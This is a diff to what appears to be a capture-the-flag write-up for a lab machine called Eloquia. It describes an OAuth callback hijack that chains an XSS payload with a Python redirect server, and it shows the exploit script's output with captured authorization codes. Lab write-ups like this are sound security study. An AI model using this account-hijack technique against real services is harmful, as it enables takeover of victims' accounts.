@@ -199,12 +199,24 @@ To do this however ill need another account in another tab that isnt being proxy
 
 Ive created another account `hacker` in another tab that ISNT being proxyed, this is going to be the account to publish the article and place the code from the proxyed session in the XSS payload then report it
 
-Ill create a python script that starts a server on my machine and ill use the `hacker` account to redirect here then 
-
+Ill create a python script that starts a server on my machine and ill use the `hacker` account to redirect here then redirect the victim to the callback endpoint
 
 ![](Pasted%20image%2020261230181528.png)
 
+Ill send them to my server
 
-
+```python
+❯❯❯ python3 exploit.py
+[+] Logged into Eloquia as ethan
+[+] Logged into Qooqle as ethan
+Running on all addresses (0.0.0.0)
+ * Running on http://127.0.0.1:80
+ * Running on http://192.168.86.128:80
+Press CTRL+C to quit
+[+] Redirecting victim to http://eloquia.htb/accounts/oauth2/qooqle/callback/?code=fY67wUFDA1jSd2kKSNbLCDKpzcGokj
+10.10.14.183 - - [30/Dec/2026 18:15:38] "GET /start HTTP/1.1" 302 -
+[+] Redirecting victim to http://eloquia.htb/accounts/oauth2/qooqle/callback/?code=kOMF7msUKSQpq9kVgSKKEAw283KZVG
+10.129.244.81 - - [30/Dec/2026 18:16:21] "GET /start HTTP/1.1" 302 -
+```
 
 
